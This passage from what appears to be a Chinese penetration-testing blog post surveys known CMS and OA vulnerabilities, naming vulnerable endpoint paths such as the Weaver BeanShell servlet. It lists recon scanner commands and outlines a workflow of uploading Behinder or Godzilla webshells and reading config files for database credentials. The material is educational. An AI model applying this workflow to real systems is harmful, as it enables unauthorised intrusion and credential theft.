+<h4 id="①-WordPress-插件-主题漏洞"><a href="#①-WordPress-插件-主题漏洞" class="headerlink" title="① WordPress (插件&#x2F;主题漏洞)"></a><strong>① WordPress (插件&#x2F;主题漏洞)</strong></h4><p>WordPress 核心代码其实很安全，但它庞大的<strong>第三方插件</strong>是重灾区。</p>
+<ul>
+<li><strong>例子</strong>：某个文件管理器插件存在漏洞，允许攻击者直接读取服务器上的 <code>wp-config.php</code>（内含数据库明文密码）。</li>
+</ul>
+<h4 id="②-Drupal-Drupalgeddon"><a href="#②-Drupal-Drupalgeddon" class="headerlink" title="② Drupal (Drupalgeddon)"></a><strong>② Drupal (Drupalgeddon)</strong></h4><ul>
+<li><strong>CVE-2014-3704 &amp; CVE-2018-7600</strong>：被称为“Drupal 炸弹”。攻击者只需访问一个特定链接，无需任何账号，就能让服务器执行命令。这是 CMS 历史上最严重的漏洞之一。</li>
+</ul>
+<h4 id="③-DedeCMS-织梦-任意文件写入"><a href="#③-DedeCMS-织梦-任意文件写入" class="headerlink" title="③ DedeCMS (织梦) 任意文件写入"></a><strong>③ DedeCMS (织梦) 任意文件写入</strong></h4><ul>
+<li>国内非常流行的 CMS。曾爆发过通过变量覆盖漏洞，在服务器上直接生成 <code>.php</code> 后门文件的漏洞，导致大量中小企业网站被挂黑链。</li>
+</ul>
+<h4 id="④-Discuz-插件命令执行"><a href="#④-Discuz-插件命令执行" class="headerlink" title="④ Discuz! 插件命令执行"></a><strong>④ Discuz! 插件命令执行</strong></h4><ul>
+<li>国内最大的论坛系统。其某些版本的插件（如某些统计插件）存在漏洞，可以通过精心构造的数据包直接控制服务器。</li>
+</ul>
+<h1 id="OA"><a href="#OA" class="headerlink" title="OA"></a>OA</h1><h3 id="1-通达-OA-T0NDA"><a href="#1-通达-OA-T0NDA" class="headerlink" title="1. 通达 OA (T0NDA)"></a>1. 通达 OA (T0NDA)</h3><p>通达 OA 在国内中小企业中使用率极高，它的漏洞历史非常辉煌，尤其是 <strong>RCE（远程代码执行）</strong> 组合拳。</p>
+<ul>
+<li><strong>典型漏洞：</strong><ul>
+<li><strong>任意用户登录 + 文件上传 RCE</strong>（2020年）：通过构造特定的请求，可以绕过身份验证直接上传 PHP 木马。</li>
+<li><strong>SQL 注入</strong>：通达 OA 早期版本在多个查询接口（如 <code>check_auth.php</code>）存在严重的注入漏洞。</li>
+</ul>
+</li>
+<li><strong>特点</strong>：漏洞链通常比较直接，利用门槛较低。</li>
+</ul>
+<h3 id="2-泛微-OA-Weaver-e-cology-e-office"><a href="#2-泛微-OA-Weaver-e-cology-e-office" class="headerlink" title="2. 泛微 OA (Weaver e-cology &#x2F; e-office)"></a>2. 泛微 OA (Weaver e-cology &#x2F; e-office)</h3><p>泛微是国内 OA 的龙头老大，其安全漏洞在大型企业渗透中非常常见。</p>
+<ul>
+<li><strong>典型漏洞：</strong><ul>
+<li><strong>BeanShell 远程代码执行</strong>（2019年）：通过 <code>/weaver/bsh.servlet.BshServlet</code> 路径，可以直接执行 Java 代码。这是泛微最出名的“神洞”。</li>
+<li><strong>SQL 注入</strong>：常见的如 <code>getSqlData</code> 接口注入，由于后端对 SQL 语句处理不当导致。</li>
+<li><strong>任意文件读取</strong>：可以读取系统的数据库配置文件（如 <code>prop</code> 文件），直接拿到数据库密码。</li>
+</ul>
+</li>
+<li><strong>特点</strong>：泛微的漏洞往往与 Java 反序列化或配置不当有关。</li>
+</ul>
+<h3 id="3-致远-OA-Seeyon"><a href="#3-致远-OA-Seeyon" class="headerlink" title="3. 致远 OA (Seeyon)"></a>3. 致远 OA (Seeyon)</h3><p>致远 OA 是基于 Java 开发的，经常作为进入内网后的跳板。</p>
+<ul>
+<li><strong>典型漏洞：</strong><ul>
+<li><strong>任意文件上传导致 RCE</strong>（2019&#x2F;2020年）：通过 <code>/seeyon/htmlofficeservlet</code> 等接口，攻击者可以绕过权限验证上传包含木马的压缩包并自动解压。</li>
+<li><strong>SESSION 泄露导致的后台进入</strong>：通过特定漏洞获取管理员 Session，无需密码直接登录后台。</li>
+</ul>
+</li>
+<li><strong>特点</strong>：文件上传漏洞多发，且利用成功率极高。</li>
+</ul>
+<h3 id="4-蓝凌-OA-Landray"><a href="#4-蓝凌-OA-Landray" class="headerlink" title="4. 蓝凌 OA (Landray)"></a>4. 蓝凌 OA (Landray)</h3><p>蓝凌 OA 在大型国企和金融机构中应用广泛。</p>
+<ul>
+<li><strong>典型漏洞：</strong><ul>
+<li><strong>任意文件读取</strong>：通过 <code>custom.jsp</code> 等路径读取敏感文件。</li>
+<li><strong>SSRF (服务端请求伪造)</strong>：攻击者可以利用 OA 服务器作为跳板，扫描或攻击内网其他不联网的服务器。</li>
+</ul>
+</li>
+<li><strong>特点</strong>：蓝凌的漏洞往往与某些第三方组件（如 EKP 框架）的漏洞捆绑在一起。</li>
+</ul>
+<hr>
+<h3 id="5-OA-系统漏洞的通用“套路”"><a href="#5-OA-系统漏洞的通用“套路”" class="headerlink" title="5. OA 系统漏洞的通用“套路”"></a>5. OA 系统漏洞的通用“套路”</h3><p>在渗透测试中，扫描 OA 漏洞通常遵循以下逻辑：</p>
+<table>
+<thead>
+<tr>
+<th><strong>步骤</strong></th>
+<th><strong>操作内容</strong></th>
+<th><strong>关键点</strong></th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>1. 识别指纹</strong></td>
+<td>通过 Web 标题、图标或路径判定厂商</td>
+<td>如 <code>e-cology</code> (泛微), <code>seeyon</code> (致远)</td>
+</tr>
+<tr>
+<td><strong>2. 探测漏洞</strong></td>
+<td>使用 Nuclei、Goby 或专门的 OA 综合扫描器</td>
+<td>优先探测 RCE 和 任意文件上传</td>
+</tr>
+<tr>
+<td><strong>3. 拿下 Shell</strong></td>
+<td>上传冰蝎 (Behinder) 或 哥斯拉 (Godzilla) 木马</td>
+<td>OA 系统多为 Java&#x2F;PHP 环境</td>
+</tr>
+<tr>
+<td><strong>4. 敏感信息</strong></td>
+<td>读取配置文件，连接数据库</td>
+<td>获取员工名单、工资条或内网 VPN 账号</td>
+</tr>
+</tbody></table>
+<h1 id="Web漏洞查找方法"><a href="#Web漏洞查找方法" class="headerlink" title="Web漏洞查找方法"></a>Web漏洞查找方法</h1><h3 id="1-指纹识别工具"><a href="#1-指纹识别工具" class="headerlink" title="1. 指纹识别工具"></a>1. 指纹识别工具</h3><p>在攻击之前，你必须先知道目标是 WordPress、Discuz 还是 ThinkPHP。</p>
+<ul>
+<li><p>WhatWeb (最常用)：</p>
+<p>不仅能识别 CMS，还能识别 Web 服务器版本、插件、甚至邮箱地址。</p>
+<p>Bash</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">whatweb http://192.168.20.135</span><br></pre></td></tr></table></figure>
+</li>
+<li><p>Wappalyzer (命令行版)：</p>
+<p>识别网站技术栈（语言、框架、数据库）。在 Kali 中可以使用 webanalyze 或浏览器插件版。</p>
+</li>
+<li><p>CMSeek：</p>
+<p>专门针对 CMS 的自动化识别工具，支持 180 多种 CMS。</p>
+<p>Bash</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">python3 cmseek.py -u http://example.com</span><br></pre></td></tr></table></figure></li>
+</ul>
+<hr>
+<h3 id="2-专项-CMS-扫描器（针对性最强）"><a href="#2-专项-CMS-扫描器（针对性最强）" class="headerlink" title="2. 专项 CMS 扫描器（针对性最强）"></a>2. 专项 CMS 扫描器（针对性最强）</h3><p>如果你已经确认了 CMS 类型，使用专项扫描器会比通用扫描器精准得多。</p>
+<ul>
+<li><p>WPScan：</p>
+<p>WordPress 玩家必备。它可以扫描过时的插件、主题，甚至是暴力破解用户名。</p>
+<p>Bash</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">wpscan --url http://target.com --enumerate p (枚举插件)</span><br></pre></td></tr></table></figure>
+</li>
+<li><p>Droopescan：</p>
+<p>针对 Drupal、Joomla、Moodle 和 SilverStripe 的扫描器。</p>
+</li>
+<li><p>JoomScan：</p>
+<p>专门针对 Joomla 系统的漏洞扫描工具。</p>
+</li>
+</ul>
+<hr>
+<h3 id="3-Web-漏洞通用扫描器（扫出具体漏洞）"><a href="#3-Web-漏洞通用扫描器（扫出具体漏洞）" class="headerlink" title="3. Web 漏洞通用扫描器（扫出具体漏洞）"></a>3. Web 漏洞通用扫描器（扫出具体漏洞）</h3><p>这些工具不关心你是什么 CMS，它们通过发送恶意 Payload 来测试常见的 SQL 注入、XSS 等。</p>
+<ul>
+<li><p>Nikto：</p>
+<p>Kali 内置的经典 Web 扫描器，能发现 6000 多个危险文件和过时软件。</p>
+<p>Bash</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nikto -h http://192.168.20.135</span><br></pre></td></tr></table></figure>
+</li>
+<li><p>Nuclei (当前最流行)：</p>
+<p>基于模板的极速扫描器。你可以使用社区维护的几千个 YAML 模板来探测各种 CVE 漏洞（包括最新的 OA 和 CMS 漏洞）。</p>
+<p>Bash</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nuclei -u http://target.com</span><br></pre></td></tr></table></figure>
+</li>
+<li><p>Uniscan：</p>
+<p>集成了文件指纹识别、目录扫描、以及简单的 SQLI&#x2F;XSS 扫描。</p>
+</li>
+</ul>
+<hr>
+<h3 id="4-辅助探测命令（手动确认）"><a href="#4-辅助探测命令（手动确认）" class="headerlink" title="4. 辅助探测命令（手动确认）"></a>4. 辅助探测命令（手动确认）</h3><ul>
+<li><p>Nmap (http-enum 脚本)：</p>
+<p>Nmap 不止能扫端口，还可以枚举 Web 目录：</p>
+<p>Bash</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nmap -sV --script http-enum 192.168.20.135</span><br></pre></td></tr></table></figure>
+</li>
+<li><p>Dirsearch &#x2F; Gobuster：</p>
+<p>用于发现隐藏的后台、备份文件（如 .tar.gz、.bak）或敏感目录。</p>
+<p>Bash</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">dirsearch -u http://192.168.20.135 -e php,txt,zip</span><br></pre></td></tr></table></figure></li>
+</ul>
+<hr>
+<h3 id="5-综合联动：MSF-中的扫描模块"><a href="#5-综合联动：MSF-中的扫描模块" class="headerlink" title="5. 综合联动：MSF 中的扫描模块"></a>5. 综合联动：MSF 中的扫描模块</h3><p>可以直接利用它内置的探测模块：</p>
+<table>
+<thead>
+<tr>
+<th><strong>模块名称</strong></th>
+<th><strong>用途</strong></th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>auxiliary/scanner/http/http_version</code></td>
+<td>识别 Web 服务器版本</td>
+</tr>
+<tr>
+<td><code>auxiliary/scanner/http/dir_scanner</code></td>
+<td>扫描 Web 目录</td>
+</tr>
+<tr>
+<td><code>auxiliary/scanner/http/wordpress_scanner</code></td>
+<td>扫描 WP 漏洞</td>
+</tr>
+<tr>
+<td><code>auxiliary/scanner/http/title</code></td>
+<td>获取所有网页标题（快速筛选目标）</td>
+</tr>
+</tbody></table>
+</article><div class="post-copyright"><div class="post-copyright__author"><span class="post-copyright-meta"><i class="fas fa-circle-user fa-fw"></i>文章作者: </span><span class="post-copyright-info"><a href="https://benbenbendang.github.io">Benben Dan</a></span></div><div class="post-copyright__type"><span class="post-copyright-meta"><i class="fas fa-square-arrow-up-right fa-fw"></i>文章链接: </span><span class="post-copyright-info"><a href="https://benbenbendang.github.io/2026/01/02/MSF%E8%8E%B7%E5%8F%96Windows%E7%9A%84shell%E5%90%8E/">https://benbenbendang.github.io/2026/01/02/MSF%E8%8E%B7%E5%8F%96Windows%E7%9A%84shell%E5%90%8E/</a></span></div><div class="post-copyright__notice"><span class="post-copyright-meta"><i class="fas fa-circle-exclamation fa-fw"></i>版权声明: </span><span class="post-copyright-info">本博客所有文章除特别声明外，均采用 <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/" target="_blank">CC BY-NC-SA 4.0</a> 许可协议。转载请注明来源 <a href="https://benbenbendang.github.io" target="_blank">BenD</a>！</span></div></div><div class="tag_share"><div class="post-meta__tag-list"><a class="post-meta__tags" href="/tags/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/">网络安全</a></div><div class="post-share"><div class="social-share" data-image="/img/bj/41.webp" data-sites="facebook,x,wechat,weibo,qq"></div><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/css/share.min.css" media="print" onload="this.media='all'"><script src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/js/social-share.min.js" defer></script></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related" href="/2026/01/03/HTB-Rustykey-WP/" title="HTB-Rustykey-WP"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/16.webp" onerror="onerror=null;src='/img/404.jpg'" alt="cover of previous post"><div class="info"><div class="info-1"><div class="info-item-1">上一篇</div><div class="info-item-2">HTB-Rustykey-WP</div></div><div class="info-2"><div class="info-item-1">HTB-Rustykey条件：rr.parker &#x2F; 8#t5HE8L!W3A 扫描靶机 1nmap -A -v -T4 10.10.11.75   得到了rustykey.htb域名，写到hosts里面，使用ldap协议获得UPN信息（userPrincipalName）   将ldap里面的Users表单导出做成用户表，然后使用bh导出内网环境 1bloodhound-python -u rr.parker -p &#x27;8#t5HE8L!W3A&#x27; -d rustykey.htb -ns 10.10.11.75 -c All --zip   可以看到HELPDESK组对T-COMPUTER3.RUSTYKEY.HTB主机有Addself作用  说明这个主机可以添加到这个组里面  然后查看一下HELPDESK组，可以修改这4个用户的密码，分别是 1234BB.MORGANGG.ANDERSONDD.ALIEE.REED   除了可以修改这四个用户的密码，还对PROTECTED OBJECTS这个组有AddMember的属性  然后继续分析其他的关系，在H...</div></div></div></a><a class="pagination-related" href="/2025/12/29/%E7%AC%AC%E5%8D%81%E4%B9%9D%E5%B1%8A%E5%85%A8%E5%9B%BD%E5%A4%A7%E5%AD%A6%E7%94%9F%E4%BF%A1%E6%81%AF%E5%AE%89%E5%85%A8%E7%AB%9E%E8%B5%9B%E6%9A%A8%E7%AC%AC%E4%B8%89%E5%B1%8A-%E2%80%9C%E9%95%BF%E5%9F%8E%E6%9D%AF%E2%80%9D%E7%BD%91%E6%95%B0%E6%99%BA%E5%AE%89%E5%85%A8%E5%A4%A7%E8%B5%9B%E5%88%9D%E8%B5%9BWP/" title="第十九届全国大学生信息安全竞赛暨第三届 “长城杯”网数智安全大赛初赛WP"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/32.webp" onerror="onerror=null;src='/img/404.jpg'" alt="cover of next post"><div class="info text-right"><div class="info-1"><div class="info-item-1">下一篇</div><div class="info-item-2">第十九届全国大学生信息安全竞赛暨第三届 “长城杯”网数智安全大赛初赛WP</div></div><div class="info-2"><div class="info-item-1">                  </div></div></div></a></nav><div class="relatedPosts"><div class="headline"><i class="fas fa-thumbs-up fa-fw"></i><span>相关推荐</span></div><div class="relatedPosts-list"><a class="pagination-related" href="/2026/01/20/%E6%B5%81%E9%87%8F%E5%88%86%E6%9E%90%E5%92%8CWindows%E5%BA%94%E6%80%A5%E5%93%8D%E5%BA%94%E7%9A%84%E9%83%A8%E5%88%86%E5%8E%9F%E5%88%9B%E9%A2%98/" title="流量分析和Windows应急响应的部分原创题(含附件)"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/55.webp" alt="cover"><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-01-20</div><div class="info-item-2">流量分析和Windows应急响应的部分原创题(含附件)</div></div><div class="info-2"><div class="info-item-1">1.misc，先给一个压缩包伪装加密，然后提供一个图片，图片使用zsteg隐写提示文件分离的压缩包解压密码，然后解压出doro.doc，rodo.doc中藏一个图片，图片下方放入flag 解压密码：GIF_LSB_Ezflag 最终flag{Ctts_get_the_flag!!} 2.使用Windows搭建一个网站，进行应急响应 开机密码：xiaochen112233 2.流量分析应急响应—流量分析 1.hack的IP地址作为flag提交 flag{192.168.20.137} 2.hack访问的端口有哪些？从小到大排序提交，flag{xx,xx,xx,xx} flag{80,433} 3,hack找到的第一个可注入网页名称是什么？ flag{shell.php} 4.hack上传的木马文件名称是什么？ flag{1233.php} 5.hack的木马key是什么？ flag{cmd} 6.靶机的系统版本是多少？hint:只需要写版本号即可 flag{6.1.7601} 7.hack执行的第一个命令是什么？ flag{dir} 8.hack获取的开机密码是多少？ flag{x...</div></div></div></a><a class="pagination-related" href="/2025/05/17/%E7%AC%AC%E4%BA%8C%E5%B1%8A%E2%80%9CParloo%E2%80%9DCTF%E5%BA%94%E6%80%A5%E5%93%8D%E5%BA%94%E6%8C%91%E6%88%98%E8%B5%9B-%E5%AD%A6%E7%94%9F%E7%BB%84%EF%BC%88CTF%EF%BC%89/" title="第二届“Parloo”CTF应急响应挑战赛-学生组（CTF）"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/33.webp" alt="cover"><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2025-05-17</div><div class="info-item-2">第二届“Parloo”CTF应急响应挑战赛-学生组（CTF）</div></div><div class="info-2"><div class="info-item-1"> title: 第二届Parloo杯CTF应急响应挑战赛date: 2025-05-18 13:23:32categories:  网络安全tags:  ctf  网络安全  应急响应  密码学  python banner_img: &#x2F;img&#x2F;df0fd0ee5e9bd441452f544d6a3b6250.png banner_img_height: 84 banner_mask_alpha: 0.3  Crypto循环锁链12311 0D 19 0E 12 2A 74 42 31 2B 25 00 07 0C 16 3927 21 03 00 28 0D 27 20 26 2C 19 00 0C 3B 04 3922 19 52 44 0D  还原思路简述 加密逻辑猜测 题面提示“每个字节被锁在一个无尽的循环中”，很像典型的环形 XOR： 1c[i] = p[i] ⊕ p[(i+1) mod N]          (0 ≤ i &lt; N)  其中 p 为明文，c 为给出的 37 字节密文。  利用已知前缀定位“起点” 已知 flag 以  1pal...</div></div></div></a><a class="pagination-related" href="/2026/05/21/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8%E4%BC%97%E6%B5%8B%E5%B9%B3%E5%8F%B0%E5%85%A8%E6%A0%88%E5%BC%80%E5%8F%91/" title="网络安全众测平台全栈开发"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/42.webp" alt="cover"><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-05-21</div><div class="info-item-2">网络安全众测平台全栈开发</div></div><div class="info-2"><div class="info-item-1">网络安全众测平台全栈开发最近把一个面向安全众测、攻防演练和漏洞审核场景的平台整理并开源了。 项目地址：https://github.com/benbenbendang/wangluoanquan-zhongce-pingtai 这个项目不是一个简单的“漏洞提交页面”，而是把从选手注册、授权资产查看、漏洞提交、风险申报、申诉处理，到管理员审核、评分、公告发布、模板下载、承诺书归档、积分排行和后台导出的一整套流程做成了线上系统。对我来说，这个项目最大的价值，不只是把页面和接口写出来，而是把真实业务流程完整跑通。   一、项目背景在众测和攻防演练场景里，最麻烦的往往不是“发现漏洞”本身，而是后续的流程管理。 如果还是靠 Excel、Word、微信群、邮件和人工汇总去处理选手提交的漏洞、风险和申诉，整个过程会非常割裂：  资产授权范围不好统一维护 漏洞附件和补充材料容易散落 审核进度、驳回原因、评分标准不透明 风险申报和漏洞审核之间缺少关联 管理员需要重复统计、重复导出、重复沟通  所以我做这个平台时，目标很明确：把“众测平台”真正做成一个完整的业务系统，而不是单点功能页面。 二、整体架...</div></div></div></a><a class="pagination-related" href="/2026/09/14/%E5%8F%A4%E6%B3%95CTF%E6%89%8B%E8%89%BA%E4%BA%BA/" title="古法CTF手艺人：AI时代下网络安全竞赛的范式转移与手艺人价值"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/36.webp" alt="cover"><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-09-14</div><div class="info-item-2">古法CTF手艺人：AI时代下网络安全竞赛的范式转移与手艺人价值</div></div><div class="info-2"><div class="info-item-1">他们是国内最后一批完整亲历“古法CTF”时代的从业者。在大模型尚未深度介入竞赛赛场的阶段，CTF的胜利依靠人类的逻辑推演、反复调试的指尖实践，以及无数个漫漫长夜里，调试至临界点迸发的思维顿悟。当AI大规模改写竞赛范式之后，这一代人的成长轨迹，也成为网络安全竞赛发展史上一道清晰的时代界碑。 1. 黄金时代：键盘上的安全匠人在圈内，“古法CTF”这个带着几分戏谑的称呼，指的是一种以人工分析、底层原理和手工利用为核心的竞赛范式。彼时没有生成式AI辅助解题，不存在大模型一键批量生成exploit、脚本与Payload。面对捕获的流量样本、编译后的二进制程序、经过多重变换的密文，选手所有突破，都必须建立在自身知识储备之上。 一场典型的古法CTF竞赛，充满大量手工化、底层化的分析工作。以USB HID键盘流量为例，选手需要先理解HID报告描述符与中断传输机制：标准键盘报告通常包含修饰键字节和若干按键Usage ID字节。若看到0x04，它对应的是字母a，而非左Alt；左Alt通常出现在修饰键字节的bit2，或对应Usage ID 0xE2；0x59则代表小键盘数字1。只有结合HID Usag...</div></div></div></a><a class="pagination-related" href="/2025/12/06/%E5%B1%80%E5%9F%9F%E7%BD%91%E5%AD%98%E6%B4%BB%E4%B8%BB%E6%9C%BA%E6%89%AB%E6%8F%8F%E5%99%A8/" title="局域网主机扫描"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/64.webp" alt="cover"><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2025-12-06</div><div class="info-item-2">局域网主机扫描</div></div><div class="info-2"><div class="info-item-1">🌐 局域网扫描器 - 开发与使用文档项目地址：https://github.com/benbenbendang/scanner_nmap 1. 项目简介本项目是一个基于 Python 开发的局域网主机扫描工具。它不仅具备强大的网络探测功能，更拥有独特的赛博朋克 (Cyberpunk) 风格图形界面。软件旨在帮助网络管理员或极客用户快速识别当前网段内的存活主机、检测操作系统类型以及开放端口。  2. 功能特性 (Features)🛠 核心功能 网卡自动识别：启动时自动读取系统网络接口信息（IP&#x2F;子网掩码），支持用户下拉选择目标网卡。 ARP 存活扫描：利用 ARP 协议（二层网络）快速、准确地发现同一局域网内的所有在线设备。 操作系统指纹识别：通过发送 ICMP 数据包并分析 TTL（生存时间）值，启发式地判断目标是 Windows、Linux&#x2F;Android 还是网络设备。 端口安全检测：对发现的主机进行常用端口（如 21, 22, 80, 445, 3389 等）扫描，评估开放服务情况。 多线程处理：扫描过程在独立线程中运行，保证界面流畅不卡顿，并提供实...</div></div></div></a><a class="pagination-related" href="/2025/05/07/WAF%E7%9A%84%E5%B8%B8%E8%A7%81%E7%BB%95%E8%BF%87%E6%96%B9%E6%B3%95/" title="WAF的常见绕过方法"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/34.webp" alt="cover"><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2025-05-07</div><div class="info-item-2">WAF的常见绕过方法</div></div><div class="info-2"><div class="info-item-1">1这个是网上看到的二向箔WAF资料，感觉挺好的，借鉴一下                   </div></div></div></a></div></div></div><div class="aside-content" id="aside-content"><div class="card-widget card-info text-center"><div class="avatar-img"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/butterfly-icon.jpg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="author-info-name">Benben Dan</div><div class="author-info-description"></div><div class="site-data"><a href="/archives/"><div class="headline">文章</div><div class="length-num">35</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">37</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">4</div></a></div><a id="card-info-btn" target="_blank" rel="noopener" href="https://github.com/benbenbendang"><i class="fab fa-github"></i><span>Follow Me</span></a><div class="card-info-social-icons"><a class="social-icon" href="https://github.com/benbenbendang" target="_blank" title="Github"><i class="fab fa-github" style="color: #24292e;"></i></a></div></div><div class="card-widget card-announcement"><div class="item-headline"><i class="fas fa-bullhorn fa-shake"></i><span>公告</span></div><div class="announcement_content">愿诸位道友心境四季如春❤</div></div><div class="sticky_layout"><div class="card-widget" id="card-toc"><div class="item-headline"><i class="fas fa-stream"></i><span>目录</span><span class="toc-percentage"></span></div><div class="toc-content"><ol class="toc"><li class="toc-item toc-level-1"><a class="toc-link" href="#%E6%89%AB%E6%8F%8F%E5%99%A8%E7%9A%84%E4%BD%BF%E7%94%A8"><span class="toc-number">1.</span> <span class="toc-text">扫描器的使用</span></a></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E6%94%BB%E5%87%BB%E6%A8%A1%E5%9D%97%E7%9A%84%E4%BD%BF%E7%94%A8"><span class="toc-number">2.</span> <span class="toc-text">攻击模块的使用</span></a></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E8%BF%9B%E5%85%A5Windows%E4%B9%8B%E5%90%8E%E7%9A%84%E6%93%8D%E4%BD%9C"><span class="toc-number">3.</span> <span class="toc-text">进入Windows之后的操作</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#1-%E5%9F%BA%E7%A1%80%E7%8E%AF%E5%A2%83%E4%B8%8E%E6%9D%83%E9%99%90%E6%84%9F%E7%9F%A5"><span class="toc-number">3.1.</span> <span class="toc-text">1. 基础环境与权限感知</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#2-%E7%A7%98%E5%AF%86%E4%BE%A6%E5%AF%9F%E4%B8%8E%E7%9B%91%E6%8E%A7"><span class="toc-number">3.2.</span> <span class="toc-text">2. 秘密侦察与监控</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#3-%E5%87%AD%E6%8D%AE%E7%AA%83%E5%8F%96%EF%BC%88%E6%8B%BF%E5%AF%86%E7%A0%81%EF%BC%89"><span class="toc-number">3.3.</span> <span class="toc-text">3. 凭据窃取（拿密码）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#4-%E6%9D%83%E9%99%90%E7%BB%B4%E6%8C%81%E4%B8%8E%E9%9A%90%E8%97%8F"><span class="toc-number">3.4.</span> <span class="toc-text">4. 权限维持与隐藏</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#5-%E7%B3%BB%E7%BB%9F%E4%BA%A4%E4%BA%92%E4%B8%8E%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F"><span class="toc-number">3.5.</span> <span class="toc-text">5. 系统交互与内网渗透</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#1-%E6%A0%B8%E5%BF%83%E6%93%8D%E4%BD%9C%EF%BC%9A%E6%96%B0%E5%BB%BA%E7%94%A8%E6%88%B7%E5%B9%B6%E6%8E%88%E6%9D%83"><span class="toc-number">3.6.</span> <span class="toc-text">1. 核心操作：新建用户并授权</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#2-%E5%BC%80%E5%90%AF%E8%BF%9C%E7%A8%8B%E6%A1%8C%E9%9D%A2%EF%BC%883389-%E7%AB%AF%E5%8F%A3%EF%BC%89"><span class="toc-number">3.7.</span> <span class="toc-text">2. 开启远程桌面（3389 端口）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#3-%E5%9C%A8-Kali-%E4%B8%8A%E8%BF%9B%E8%A1%8C%E7%99%BB%E5%BD%95%E8%BF%9E%E6%8E%A5"><span class="toc-number">3.8.</span> <span class="toc-text">3. 在 Kali 上进行登录连接</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#MSF-%E7%9A%84%E2%80%9C%E4%B8%80%E9%94%AE%E6%87%92%E4%BA%BA%E2%80%9D%E5%91%BD%E4%BB%A4"><span class="toc-number">3.9.</span> <span class="toc-text">MSF 的“一键懒人”命令</span></a></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E5%8F%8D%E5%BC%B9shell%E7%94%9F%E6%88%90"><span class="toc-number">4.</span> <span class="toc-text">反弹shell生成</span></a></li><li class="toc-item toc-level-1"><a class="toc-link" href="#web%E6%A8%A1%E5%9D%97%E7%9A%84%E4%BD%BF%E7%94%A8%E6%96%B9%E6%B3%95"><span class="toc-number">5.</span> <span class="toc-text">web模块的使用方法</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#1-%E7%AC%AC%E4%B8%80%E6%AD%A5%EF%BC%9A%E6%8C%87%E7%BA%B9%E8%AF%86%E5%88%AB%E4%B8%8E%E7%9B%AE%E5%BD%95%E6%8E%A2%E6%B5%8B"><span class="toc-number">5.1.</span> <span 